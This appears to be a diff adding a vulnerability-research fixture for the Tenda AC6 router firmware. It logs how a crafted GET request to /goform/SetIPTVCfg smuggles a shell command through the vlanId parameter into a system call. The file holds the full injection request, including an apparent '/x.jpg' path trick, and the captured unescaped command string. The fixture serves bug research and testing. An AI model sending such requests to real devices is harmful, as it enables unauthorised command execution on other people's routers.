@@ -1,0 +1,10 @@
+Tenda AC6 V15.03.05.16 - SetIPTVCfg doSystemCmd interception
+Vendor httpd under qemu-arm-static; GOT shim logs doSystemCmd format + arg.
+
+request: GET /goform/SetIPTVCfg/x.jpg?stbEn=1&list=abc&vlanId=";touch /tmp/ac6-iptv;"&iptvType=1
+captured doSystemCmd calls:
+  nvram set adv.iptv.stballvlans="%s"|abc|
+  nvram set adv.iptv.stbpvid="%s"|";touch /tmp/ac6-iptv;"|
+
+fixture note: the shim logs but does not execute the formatted command.
+batch note: same root-cause family as CVE22 (AC18).
